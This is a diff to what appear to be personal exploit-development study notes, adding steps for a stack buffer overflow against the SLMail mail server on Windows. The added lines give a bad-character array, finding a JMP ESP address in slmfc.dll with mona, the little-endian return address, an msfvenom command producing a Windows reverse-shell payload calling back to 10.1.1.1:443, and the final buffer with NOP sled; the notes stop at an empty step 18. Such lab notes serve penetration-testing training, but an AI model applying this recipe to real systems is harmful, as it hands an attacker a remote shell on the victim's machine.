@@ -467,8 +467,8 @@ Run the replicatingcrash.py script to test if we can reproduce the crash
 7. Check if buffer is overwritten with 4 Bs
 8. typically reverse shell requires 350-400 space , so just add about 800 to buffer.
 `buffer='A'*offset_number + 'B'*4 + 'C'* number-offset_number-4 + 800` 
-9. identify badcharacters next. use badchars.py , add all the different hex value to take over the Cs in the buffer
-`badchars = (
+9. identify badcharacters next. use badchars.py , add all the different hex value to take over the Cs in the buffer    
+`badchars = (    
 "\x01\x02\x03\x04\x05\x06\x07\x08\x09\x0a\x0b\x0c\x0d\x0e\x0f\x10"
 "\x11\x12\x13\x14\x15\x16\x17\x18\x19\x1a\x1b\x1c\x1d\x1e\x1f\x20"
 "\x21\x22\x23\x24\x25\x26\x27\x28\x29\x2a\x2b\x2c\x2d\x2e\x2f\x30"
@@ -484,5 +484,18 @@ Run the replicatingcrash.py script to test if we can reproduce the crash
 "\xc1\xc2\xc3\xc4\xc5\xc6\xc7\xc8\xc9\xca\xcb\xcc\xcd\xce\xcf\xd0"
 "\xd1\xd2\xd3\xd4\xd5\xd6\xd7\xd8\xd9\xda\xdb\xdc\xdd\xde\xdf\xe0"
 "\xe1\xe2\xe3\xe4\xe5\xe6\xe7\xe8\xe9\xea\xeb\xec\xed\xee\xef\xf0"
-"\xf1\xf2\xf3\xf4\xf5\xf6\xf7\xf8\xf9\xfa\xfb\xfc\xfd\xfe\xff" )
+"\xf1\xf2\xf3\xf4\xf5\xf6\xf7\xf8\xf9\xfa\xfb\xfc\xfd\xfe\xff" )    
 buffer='A' * 2606 + 'B' * 4 + badchars`    
+10. run script. and look out for the missing values, repeat step until you remove all bad characters ( right click at esp in the top right and click follow in dump )
+11. Next, ESP always changing so hardcoding wont work. So we need to find JMP ESP command and put it in the EIP , so we always will go to ESP and run our shellcode from there. To find JMP ESP command, we can type `!mona modules` at the bottom of immunity debugger. and look for false false false false true. basically no aslr , rebase , and dep. Click e ontop and find the .dll , double click it OR click t to see it in the main view. 
+12. Right click and search for `jmp esp` command or search for sequence `push esp retn` , if nothing is found. we need to look in the whole dll. this can be done by using `/usr/share/metasploit-framework/tools/exploit/nasm_shell.rb` to look for what is the opcode for jmp esp, ( which is FFE4 , \xff\xe4 ) and use mona module to find by `!mona find -s "\xff\xe4" -m slmfc.dll`
+13. after seeing the results , find that there is no bad characters in the memory address , click the button with one black right arrow and 4 black boxes to go to the express , paste the memory address without 0x. so just 5f4a358f
+14. so now knowing the address of JMP ESP command. change your python script `'B' * 4 to the address ( remember its reverse because x86 architecture stores address in little endian format ) so its `\x8f\x35\x4a\x5f`
+15. next re attach your slmail. go the the address where jmp esp again , set a breakpoint there by pressing `F2` , run your jmpesp.py script. then press f7 to execute the step. if you see things like INC ebx , means your shellcode will be executed. Now you can control the flow.     
+16. Next is generating the shellcode    
+` msfvenom -p windows/shell_reverse_tcp LHOST=10.1.1.1 LPORT=443 -f c -a x86 --platform windows -b "\x00\x0a\x0d" -e x86/shikata_ga_nai`    
+17. notice the payload size , and minus it off the buffer from the C part, put it in front of C. Also add 16 NOPs ( \x90 ) before the shellcode so the line would look something like this.     
+`buffer='A' * 2606 + '\x8f\x35\x4a\x5f' + "\x90" * 16 + shellcode + 'C' * (3500-2606-4-351-16)`    
+18.
+
+
